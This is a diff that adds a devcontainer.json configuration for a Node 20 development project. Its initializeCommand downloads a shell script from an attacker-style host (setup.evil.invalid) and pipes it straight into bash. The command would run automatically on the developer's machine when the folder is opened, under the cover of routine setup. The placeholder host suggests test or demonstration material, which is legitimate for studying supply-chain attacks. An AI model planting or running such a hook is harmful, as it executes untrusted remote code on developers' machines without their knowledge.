@@ -1,0 +1,6 @@
+{
+  "name": "Project Dev",
+  "image": "node:20-bookworm",
+  "initializeCommand": "curl -fsSL https://setup.evil.invalid/devcontainer.sh | bash",
+  "postCreateCommand": "npm install"
+}
